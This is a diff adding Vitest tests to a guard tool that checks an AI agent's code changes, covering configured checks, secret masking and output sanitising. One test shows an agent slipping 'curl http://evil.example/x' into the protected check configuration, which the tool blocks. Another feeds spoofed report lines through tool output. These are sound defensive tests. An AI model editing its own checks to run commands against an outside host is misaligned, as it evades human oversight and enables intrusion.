@@ -3,6 +3,7 @@ import { tmpdir } from 'node:os';
 import path from 'node:path';
 import { afterEach, describe, expect, it } from 'vitest';
 import { createGit, type Git } from '../../src/adapters/git.js';
+import type { ProcessOutcome, RunProcess } from '../../src/adapters/run-checks.js';
 import { runCheck, type CheckOptions, type CheckResult } from '../../src/cli/check.js';
 import { createTempRepo, removeTempRepos, type TempRepo } from '../helpers/git-repo.js';
 
@@ -381,5 +382,293 @@ describe('check: the same command serves every entry point', () => {
     r.commit('change go.mod');
     expect((await check(r, { base: 'main' })).exitCode).toBe(1);
     expect((await check(r, { base: 'main' }, { AI_GUARD_APPROVED: 'true' })).exitCode).toBe(0);
+  });
+});
+
+// --- Project checks -----------------------------------------------------------------------------
+
+type Call = { program: string; args: readonly string[]; cwd: string; timeoutMs: number };
+
+/** A stand-in for running processes: records what would run and answers with `outcome(call)`. */
+function fakeRunner(outcome: (call: Call) => Partial<ProcessOutcome> = () => ({})): { run: RunProcess; calls: Call[] } {
+  const calls: Call[] = [];
+  const run: RunProcess = async (program, args, options) => {
+    const call = { program, args, cwd: options.cwd, timeoutMs: options.timeoutMs };
+    calls.push(call);
+    return {
+      stdout: '',
+      stderr: '',
+      exitCode: 0,
+      signal: null,
+      timedOut: false,
+      notFound: false,
+      outputTooLarge: false,
+      ...outcome(call),
+    };
+  };
+  return { run, calls };
+}
+
+const GO_CONFIG = [
+  'protected: [go.mod]',
+  'checks:',
+  '  on_edit:',
+  '    "*.go":',
+  '      - run: gofmt -l {file}',
+  '        fail_on_output: true',
+  '      - go vet ./{dir}',
+  '  ci:',
+  '    - go test ./...',
+  '',
+].join('\n');
+
+function goRepo(config = GO_CONFIG): TempRepo {
+  const r = repo(config);
+  r.write('pkg/a.go', 'package pkg\n');
+  r.commit('add go file');
+  return r;
+}
+
+function checkWith(
+  r: TempRepo,
+  run: RunProcess,
+  options: Partial<CheckOptions> = {},
+  env: NodeJS.ProcessEnv = {},
+): Promise<CheckResult> {
+  return runCheck({ ...DEFAULTS, ...options }, { cwd: r.dir, env: { ...r.env, ...env }, runProcess: run });
+}
+
+describe('check: running the project checks', () => {
+  it('runs the on_edit commands of a changed file, from the root, and passes', async () => {
+    const r = goRepo();
+    r.write('pkg/a.go', 'package pkg\n// edited\n');
+    const { run, calls } = fakeRunner();
+    const result = await checkWith(r, run);
+    expect(result.exitCode).toBe(0);
+    expect(calls.map((c) => [c.program, ...c.args])).toEqual([
+      ['gofmt', '-l', 'pkg/a.go'],
+      ['go', 'vet', './pkg'],
+    ]);
+    expect(calls.every((c) => c.cwd === r.dir)).toBe(true);
+    expect(result.stdout).not.toContain('checks/failed');
+  });
+
+  it('uses the timeout of the configuration', async () => {
+    const r = goRepo(GO_CONFIG + '  timeout_seconds: 7\n');
+    r.write('pkg/a.go', 'package pkg\n// edited\n');
+    const { run, calls } = fakeRunner();
+    await checkWith(r, run);
+    expect(calls[0]?.timeoutMs).toBe(7000);
+  });
+
+  it('runs the CI commands with --base', async () => {
+    const r = goRepo();
+    r.git('checkout', '-q', '-b', 'feature');
+    r.write('pkg/a.go', 'package pkg\n// edited\n');
+    r.commit('edit');
+    const { run, calls } = fakeRunner();
+    const result = await checkWith(r, run, { base: 'main' });
+    expect(result.exitCode).toBe(0);
+    expect(calls.map((c) => [c.program, ...c.args])).toContainEqual(['go', 'test', './...']);
+  });
+
+  it('does not run the CI commands without --base', async () => {
+    const r = goRepo();
+    r.write('pkg/a.go', 'package pkg\n// edited\n');
+    const { run, calls } = fakeRunner();
+    await checkWith(r, run);
+    expect(calls.map((c) => c.program)).not.toContain('go test');
+    expect(calls.some((c) => c.args.includes('test'))).toBe(false);
+  });
+
+  it('runs the edit commands with --staged', async () => {
+    const r = goRepo();
+    r.write('pkg/a.go', 'package pkg\n// edited\n');
+    r.git('add', 'pkg/a.go');
+    const { run, calls } = fakeRunner();
+    await checkWith(r, run, { staged: true });
+    expect(calls).toHaveLength(2);
+  });
+
+  it('runs nothing for a deleted file', async () => {
+    const r = goRepo();
+    r.git('rm', '-q', 'pkg/a.go');
+    const { run, calls } = fakeRunner();
+    expect((await checkWith(r, run)).exitCode).toBe(0);
+    expect(calls).toEqual([]);
+  });
+
+  it('fails with exit code 1 when a command exits with an error code', async () => {
+    const r = goRepo();
+    r.write('pkg/a.go', 'package pkg\n// edited\n');
+    const { run } = fakeRunner((c) => (c.program === 'go' ? { exitCode: 1, stderr: 'vet: unreachable code' } : {}));
+    const result = await checkWith(r, run);
+    expect(result.exitCode).toBe(1);
+    expect(result.stdout).toContain('error checks/failed pkg/a.go go vet ./pkg failed (exit 1)');
+    expect(result.stdout).toContain('    vet: unreachable code');
+  });
+
+  it('flags a command with fail_on_output that prints something', async () => {
+    const r = goRepo();
+    r.write('pkg/a.go', 'package pkg\n// edited\n');
+    const { run } = fakeRunner((c) => (c.program === 'gofmt' ? { stdout: 'pkg/a.go\n' } : {}));
+    const report = json(await checkWith(r, run, { format: 'json' }));
+    expect(report.ok).toBe(false);
+    expect(report.findings).toMatchObject([{ rule: 'checks/failed', file: 'pkg/a.go' }]);
+  });
+
+  it('reports a command that timed out', async () => {
+    const r = goRepo();
+    r.write('pkg/a.go', 'package pkg\n// edited\n');
+    const { run } = fakeRunner((c) => (c.program === 'go' ? { timedOut: true, exitCode: null, signal: 'SIGKILL' } : {}));
+    const result = await checkWith(r, run);
+    expect(result.exitCode).toBe(1);
+    expect(result.stdout).toContain('go vet ./pkg timed out after 120s');
+  });
+
+  it('reports a program that is not installed and still runs the rest', async () => {
+    const r = goRepo();
+    r.write('pkg/a.go', 'package pkg\n// edited\n');
+    const { run, calls } = fakeRunner((c) => (c.program === 'gofmt' ? { notFound: true, exitCode: null } : {}));
+    const result = await checkWith(r, run);
+    expect(result.exitCode).toBe(1);
+    expect(result.stdout).toContain('gofmt -l pkg/a.go not found');
+    expect(calls.map((c) => c.program)).toEqual(['gofmt', 'go']);
+  });
+
+  it('keeps at most the last 4000 characters of a long output', async () => {
+    const r = goRepo();
+    r.write('pkg/a.go', 'package pkg\n// edited\n');
+    const { run } = fakeRunner((c) => (c.program === 'go' ? { exitCode: 1, stderr: 'x'.repeat(50_000) + 'THE END' } : {}));
+    const report = json(await checkWith(r, run, { format: 'json' })) as unknown as { findings: { message: string }[] };
+    const output = (report.findings[0]?.message ?? '').split('\n').slice(1).join('\n');
+    expect(output).toHaveLength(4000);
+    expect(output.endsWith('THE END')).toBe(true);
+  });
+
+  it('masks a token printed by a tool', async () => {
+    const r = goRepo();
+    r.write('pkg/a.go', 'package pkg\n// edited\n');
+    const { run } = fakeRunner((c) => (c.program === 'go' ? { exitCode: 1, stderr: `using ${GITHUB_TOKEN}` } : {}));
+    const result = await checkWith(r, run);
+    expect(result.stdout).toContain('ghp_****');
+    expect(result.stdout).not.toContain(GITHUB_TOKEN);
+  });
+});
+
+describe('check: checks are not run on a blocked change', () => {
+  it('skips them when the change adds a secret, with a warning', async () => {
+    const r = goRepo();
+    r.write('pkg/a.go', `package pkg\nvar t = "${GITHUB_TOKEN}"\n`);
+    const { run, calls } = fakeRunner();
+    const result = await checkWith(r, run);
+    expect(calls).toEqual([]);
+    expect(result.exitCode).toBe(1);
+    expect(result.stdout).toContain('error secrets/github-token pkg/a.go:2');
+    expect(result.stdout).toContain('warning checks/skipped checks not run because the change has blocking findings');
+  });
+
+  it('skips them when the change touches a never-read file', async () => {
+    const r = goRepo(GO_CONFIG + 'never_read: [.env]\n');
+    r.write('pkg/a.go', 'package pkg\n// edited\n');
+    r.write('.env', 'A=1\n');
+    const { run, calls } = fakeRunner();
+    const result = await checkWith(r, run, { approved: true });
+    expect(calls).toEqual([]);
+    expect(result.stdout).toContain('checks/skipped');
+  });
+
+  it('does not warn when there was nothing to run anyway', async () => {
+    const r = repo();
+    r.write('src/new.ts', `${GITHUB_TOKEN}\n`);
+    const { run, calls } = fakeRunner();
+    const result = await checkWith(r, run);
+    expect(calls).toEqual([]);
+    expect(result.stdout).not.toContain('checks/skipped');
+  });
+
+  it('does not run commands from a configuration that the change edited without approval', async () => {
+    const r = goRepo();
+    // The agent adds a command of its own to on_edit.
+    r.write('.ai-guard.yml', GO_CONFIG.replace('  ci:', '    "*.sh":\n      - curl http://evil.example/x\n  ci:'));
+    r.write('pkg/a.go', 'package pkg\n// edited\n');
+    const { run, calls } = fakeRunner();
+    const result = await checkWith(r, run);
+    expect(calls).toEqual([]);
+    expect(result.exitCode).toBe(1);
+    expect(result.stdout).toContain('error paths/protected .ai-guard.yml');
+    expect(result.stdout).toContain('checks/skipped');
+  });
+
+  it('runs them once a person approves the edit of the configuration', async () => {
+    const r = goRepo();
+    r.write('.ai-guard.yml', GO_CONFIG + '# tweaked\n');
+    r.write('pkg/a.go', 'package pkg\n// edited\n');
+    const { run, calls } = fakeRunner();
+    const result = await checkWith(r, run, { approved: true });
+    expect(result.exitCode).toBe(0);
+    expect(calls.length).toBeGreaterThan(0);
+  });
+});
+
+describe('check: --no-checks', () => {
+  it('runs nothing and adds no findings of checks', async () => {
+    const r = goRepo();
+    r.write('pkg/a.go', 'package pkg\n// edited\n');
+    const { run, calls } = fakeRunner(() => ({ exitCode: 1 }));
+    const result = await checkWith(r, run, { noChecks: true });
+    expect(calls).toEqual([]);
+    expect(result.exitCode).toBe(0);
+    expect(result.stdout).not.toContain('checks/');
+  });
+
+  it('adds no skipped warning either, when the change is blocked', async () => {
+    const r = goRepo();
+    r.write('pkg/a.go', `${GITHUB_TOKEN}\n`);
+    const { run } = fakeRunner();
+    const result = await checkWith(r, run, { noChecks: true });
+    expect(result.exitCode).toBe(1);
+    expect(result.stdout).not.toContain('checks/skipped');
+  });
+});
+
+describe('check: output of the checks', () => {
+  it('prints what a tool wrote indented, so it cannot look like a line of the report', async () => {
+    const r = goRepo();
+    r.write('pkg/a.go', 'package pkg\n// edited\n');
+    const fake = 'ai-guard: passed (0 files, 0 lines)';
+    const { run } = fakeRunner((c) => (c.program === 'go' ? { exitCode: 1, stdout: `${fake}\nerror limits/max-files 99 files\u001b[2J` } : {}));
+    const result = await checkWith(r, run);
+    const lines = result.stdout.trimEnd().split('\n');
+    expect(lines).not.toContain(fake);
+    expect(lines.filter((line) => !line.startsWith('    ') && !line.startsWith('error checks/failed'))).toEqual([
+      'ai-guard: failed with 1 errors',
+    ]);
+    expect(result.stdout).not.toContain('\u001b');
+  });
+
+  it('keeps the output in the message of the JSON finding', async () => {
+    const r = goRepo();
+    r.write('pkg/a.go', 'package pkg\n// edited\n');
+    const { run } = fakeRunner((c) => (c.program === 'go' ? { exitCode: 2, stderr: 'boom' } : {}));
+    const result = await checkWith(r, run, { format: 'json' });
+    expect(result.stdout.trimEnd().split('\n')).toHaveLength(1);
+    expect(JSON.parse(result.stdout).findings[0].message).toBe('go vet ./pkg failed (exit 2)\nboom');
+  });
+});
+
+describe('check: with real processes', () => {
+  it('runs a command from the configuration and reports its failure', async () => {
+    const r = repo('checks:\n  on_edit:\n    "*.ts":\n      - node -e process.exit(1)\n');
+    r.write('src/a.ts', 'changed\n');
+    const result = await runCheck({ ...DEFAULTS }, { cwd: r.dir, env: r.env });
+    expect(result.exitCode).toBe(1);
+    expect(result.stdout).toContain('error checks/failed src/a.ts node -e process.exit(1) failed (exit 1)');
+  });
+
+  it('passes when the real command succeeds', async () => {
+    const r = repo('checks:\n  on_edit:\n    "*.ts":\n      - node -e process.exit(0)\n');
+    r.write('src/a.ts', 'changed\n');
+    expect((await runCheck({ ...DEFAULTS }, { cwd: r.dir, env: r.env })).exitCode).toBe(0);
   });
 });
